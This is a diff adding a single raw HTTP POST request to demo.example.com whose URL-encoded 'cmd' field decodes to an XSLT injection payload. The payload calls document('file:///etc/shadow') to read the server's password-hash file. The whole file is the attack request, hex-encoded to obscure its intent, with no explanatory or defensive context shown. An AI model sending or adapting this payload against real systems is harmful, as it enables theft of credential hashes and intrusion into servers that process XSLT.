@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 196
+Connection: close
+
+cmd=%3C%78%73%6C%3A%76%61%72%69%61%62%6C%65%20%6E%61%6D%65%3D%22%78%22%20%73%65%6C%65%63%74%3D%22%64%6F%63%75%6D%65%6E%74%28%27%66%69%6C%65%3A%2F%2F%2F%65%74%63%2F%73%68%61%64%6F%77%27%29%22%2F%3E
